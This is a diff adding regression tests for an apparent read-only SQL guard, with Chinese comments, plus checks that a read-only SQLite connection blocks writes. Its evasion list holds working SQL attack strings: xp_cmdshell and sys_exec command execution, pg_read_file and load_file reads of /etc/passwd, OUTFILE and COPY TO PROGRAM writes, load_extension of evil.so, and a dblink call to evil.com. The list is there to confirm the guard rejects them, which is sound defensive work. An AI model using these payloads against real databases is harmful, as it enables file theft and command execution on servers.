@@ -234,6 +234,87 @@ def main():
         chk('_db_norm_sql 的两条返回路径都过了守卫', _src.count('_db_assert_readonly(') >= 2,
             '出现次数=%d' % _src.count('_db_assert_readonly('))
 
+        # ---- 红队绕过用例（2026-12-22：初版守卫实测被绕过 10/15 条，加固后复测）----
+        # 初版只查首词 + 少量关键字，实测下列全部原样放行：load_extension（SQLite RCE）、
+        # lo_export/pg_write_file（任意文件写）、lo_import/pg_read_file（任意文件读）、
+        # xp_cmdshell（MSSQL 命令执行）、OPENROWSET（读文件）、sys_exec（MySQL UDF）、
+        # dblink（外连）、以及 `SELECT 1 /**/ INTO /**/ OUTFILE ...`（注释打穿 \s+）。
+        EVASION = [
+            ('SQLite 加载扩展 RCE', "SELECT load_extension('/tmp/evil.so')"),
+            ('PG lo_export 任意文件写', "SELECT lo_export(1234, '/tmp/pwned')"),
+            ('PG lo_import 任意文件读', "SELECT lo_import('/etc/passwd')"),
+            ('PG pg_read_file', "SELECT pg_read_file('/etc/passwd')"),
+            ('PG pg_write_file', "SELECT pg_write_file('/tmp/x','p')"),
+            ('MSSQL xp_cmdshell 命令执行', "SELECT xp_cmdshell('whoami')"),
+            ('MSSQL OPENROWSET 读文件', "SELECT * FROM OPENROWSET(BULK N'/etc/passwd', SINGLE_CLOB) AS x"),
+            ('MySQL sys_exec UDF', "SELECT sys_exec('id')"),
+            ('MySQL load_file 读文件', "SELECT load_file('/etc/passwd')"),
+            ('PG dblink 外连', "SELECT * FROM dblink('host=evil.com','SELECT 1') AS t(a int)"),
+            ('SQLite writefile', "SELECT writefile('/tmp/x','p')"),
+            ('注释打穿 INTO OUTFILE', "SELECT 1 /**/ INTO /**/ OUTFILE '/tmp/pwned'"),
+            ('MySQL 条件注释内 OUTFILE', "SELECT /*!50000 1 INTO OUTFILE '/tmp/x' */"),
+            ('PG COPY TO PROGRAM', "WITH x AS (SELECT 1) COPY t TO PROGRAM 'id'"),
+        ]
+        leaked = []
+        for name, sql in EVASION:
+            try:
+                mod._db_norm_sql(sql)
+                leaked.append(name)
+            except ValueError:
+                pass
+        chk('红队绕过用例全部被拒（%d 条）' % len(EVASION), not leaked, leaked)
+
+        # 剥注释不得误伤合法查询（含此前被堆叠检查误伤的「合法尾注释」）
+        LEGIT = [
+            ('合法尾注释', 'SELECT * FROM t; -- done'),
+            ('合法块注释', 'SELECT /* 取活跃用户 */ * FROM t WHERE act=1'),
+            ('列名含危险词子串', 'SELECT lo_import_count FROM t'),
+            ('字面量含写词', "SELECT * FROM t WHERE note = 'please delete me'"),
+        ]
+        blocked = []
+        for name, sql in LEGIT:
+            try:
+                mod._db_norm_sql(sql)
+            except Exception as e:
+                blocked.append(name + ': ' + str(e)[:50])
+        chk('剥注释与黑名单不误伤合法查询（%d 条）' % len(LEGIT), not blocked, blocked)
+
+        # ---- 第二层防线：连接层只读（真库端到端）----
+        # 关键字黑名单**永远不可能完备**，所以真正的兜底是驱动层只读。
+        # 这里用真实 sqlite 库验证：即使**绕过守卫**把写语句直接送进 _db_sql_exec，
+        # 驱动也必须拒绝，且磁盘上的数据与表结构不得有任何改动。
+        import sqlite3 as _sq, tempfile as _tf
+        _d = _tf.mkdtemp()
+        _dbp = os.path.join(_d, 'ro.db')
+        _c = _sq.connect(_dbp)
+        _c.execute('CREATE TABLE users(id INTEGER, name TEXT)')
+        _c.executemany('INSERT INTO users VALUES (?,?)', [(1, 'alice'), (2, 'bob')])
+        _c.commit(); _c.close()
+        _cfg = {'kind': 'sqlite', 'host': None, 'port': None, 'database': _dbp,
+                'user': None, 'password': None}
+        _wblocked = []
+        for _n, _sql in [('INSERT', 'INSERT INTO users VALUES (9,\'eve\')'),
+                         ('UPDATE', 'UPDATE users SET name=\'x\''),
+                         ('DROP', 'DROP TABLE users'),
+                         ('CREATE', 'CREATE TABLE evil(a int)')]:
+            try:
+                mod._db_sql_exec(_cfg, _sql, 100)      # 注意：**不经守卫**，直接送驱动
+                _wblocked.append(_n + ' 竟然写成功')
+            except ValueError as e:
+                _wblocked.append(_n + ' 被守卫拦下（未验证到驱动层）: ' + str(e)[:30])
+            except Exception:
+                pass                                    # 驱动层拒绝 = 预期结果
+        chk('绕过守卫后驱动层仍拒绝写入（sqlite 只读连接）', not _wblocked, _wblocked)
+        _r = mod._db_sql_exec(_cfg, 'SELECT id,name FROM users ORDER BY id', 100)
+        chk('只读连接不影响正常查询', _r['rows'] == [[1, 'alice'], [2, 'bob']], _r['rows'])
+        _c2 = _sq.connect(_dbp)
+        _rows = _c2.execute('SELECT id,name FROM users ORDER BY id').fetchall()
+        _tabs = [t[0] for t in _c2.execute(
+            "SELECT name FROM sqlite_master WHERE type='table'").fetchall()]
+        _c2.close()
+        chk('磁盘上的数据与表结构均未被改动',
+            _rows == [(1, 'alice'), (2, 'bob')] and _tabs == ['users'], (_rows, _tabs))
+
         # ---- Origin: null 的安全默认与显式开关（2026-12-22 安全评审）----
         # 浏览器对 sandbox iframe / file:// / data: 都发 Origin: null。
         # 原实现无条件放行且 _cors() 把 null 回显成 ACAO → 恶意网页可借 sandbox iframe
